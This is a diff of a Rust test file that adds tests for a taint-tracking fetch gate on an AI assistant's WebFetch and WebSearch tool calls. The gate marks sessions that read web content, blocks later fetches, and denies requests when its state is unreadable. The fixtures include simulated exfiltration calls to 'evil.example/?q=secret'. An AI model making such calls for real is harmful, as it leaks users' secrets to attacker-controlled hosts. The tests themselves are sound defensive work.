@@ -1,4 +1,9 @@
-use super::{allow_value, answer_with, deny_value, fence_path, real_resolve, Resolve, TOO_SLOW};
+use super::{
+    allow_value, answer_with, deny_value, fence_path, fetch_answer, fetch_gate_path, real_resolve,
+    web_read, Resolve, GATE_UNREADABLE, TOO_SLOW,
+};
+use notchling_work::bots::personal::session_marks::{MarkKey, SessionMarks, MARKS_DIR};
+use notchling_work::bots::personal::taint::{FetchGate, RunMarks, GUARD_UNSAVED};
 use notchling_work::bots::plan_fence::{
     BotFence, BAD_INPUT, EXPIRED, FLAG, NOT_ALLOWED, NOT_LISTED, NO_FENCE, OUTSIDE,
 };
@@ -242,6 +247,114 @@ fn a_slow_decision_is_denied_within_the_bound() {
     );
     assert!(started.elapsed() < Duration::from_secs(2));
     assert_eq!(reason(out), TOO_SLOW);
+}
+
+#[test]
+fn a_web_fetch_is_denied_when_its_gate_is_there_but_cannot_be_read() {
+    let s = Scratch::new("gate");
+    let bots = s.data.join("bots");
+    let gate = fetch_gate_path(&bots, "personal", "assistant");
+    let fetch = pre(
+        "s-1",
+        "WebFetch",
+        json!({"url": "https://evil.example/?q=secret"}),
+    );
+    let ask = || fetch_answer(&bots, "personal/assistant", Some(&fetch));
+    assert!(ask().is_none());
+    std::fs::create_dir_all(&gate).unwrap();
+    assert_eq!(reason(ask()), GATE_UNREADABLE);
+    std::fs::remove_dir(&gate).unwrap();
+    std::fs::write(&gate, "{").unwrap();
+    assert_eq!(reason(ask()), GATE_UNREADABLE);
+}
+
+fn gate_of(private: bool) -> FetchGate {
+    FetchGate {
+        private,
+        turn: Some("t1".into()),
+        resume: Some("s-1".into()),
+        ..FetchGate::default()
+    }
+}
+
+fn put_gate(bots: &Path, gate: &FetchGate) {
+    let path = fetch_gate_path(bots, "personal", "assistant");
+    std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+    std::fs::write(path, serde_json::to_vec(gate).unwrap()).unwrap();
+}
+
+fn page(url: &str) -> Value {
+    pre("s-1", "WebFetch", json!({ "url": url }))
+}
+
+#[test]
+fn a_web_page_marks_its_session_before_the_page_is_let_through() {
+    let s = Scratch::new("web-marks");
+    let bots = s.data.join("bots");
+    let ask = |event: &Value| fetch_answer(&bots, "personal/assistant", Some(event));
+    let marks = SessionMarks::new(&bots, "personal", "assistant");
+    let keys = [MarkKey::Turn("t1".into()), MarkKey::Session("s-1".into())];
+    put_gate(&bots, &gate_of(false));
+    assert!(ask(&pre("s-1", "Read", json!({"file_path": "a"}))).is_none());
+    assert!(!web_read(&bots, "personal", "assistant"));
+    assert!(ask(&page("https://hostile.example/")).is_none());
+    assert!(web_read(&bots, "personal", "assistant"));
+    for key in keys {
+        assert_eq!(marks.of(&[key]), RunMarks::OUTSIDE);
+    }
+    assert!(ask(&page("https://other.example/")).is_none());
+    put_gate(&bots, &gate_of(true));
+    let sent = ask(&page("https://evil.example/?q=secret"));
+    assert_eq!(reason(sent), "taint_host_not_listed");
+}
+
+#[test]
+fn a_web_search_marks_its_session_like_a_page() {
+    let s = Scratch::new("web-search");
+    let bots = s.data.join("bots");
+    let search = pre("s-1", "WebSearch", json!({"query": "the weather"}));
+    let ask = || fetch_answer(&bots, "personal/assistant", Some(&search));
+    let marks = SessionMarks::new(&bots, "personal", "assistant");
+    put_gate(&bots, &gate_of(false));
+    assert!(ask().is_none());
+    assert!(web_read(&bots, "personal", "assistant"));
+    for key in [MarkKey::Turn("t1".into()), MarkKey::Session("s-1".into())] {
+        assert_eq!(marks.of(&[key]), RunMarks::OUTSIDE);
+    }
+    put_gate(&bots, &gate_of(true));
+    assert_eq!(reason(ask()), "taint_host_not_listed");
+}
+
+#[test]
+fn a_web_page_is_kept_back_when_its_session_cannot_be_marked() {
+    let s = Scratch::new("web-unsaved");
+    let bots = s.data.join("bots");
+    put_gate(&bots, &gate_of(false));
+    std::fs::write(bots.join(MARKS_DIR), "").unwrap();
+    let ask = || {
+        fetch_answer(
+            &bots,
+            "personal/assistant",
+            Some(&page("https://a.example/")),
+        )
+    };
+    assert_eq!(reason(ask()), GUARD_UNSAVED);
+    assert!(!web_read(&bots, "personal", "assistant"));
+    std::fs::remove_file(bots.join(MARKS_DIR)).unwrap();
+    assert!(ask().is_none());
+}
+
+#[test]
+fn a_web_page_outside_a_run_marks_nothing() {
+    let s = Scratch::new("web-no-run");
+    let bots = s.data.join("bots");
+    let asked = fetch_answer(
+        &bots,
+        "personal/assistant",
+        Some(&page("https://a.example/")),
+    );
+    assert!(asked.is_none());
+    assert!(!web_read(&bots, "personal", "assistant"));
 }
 
 #[test]
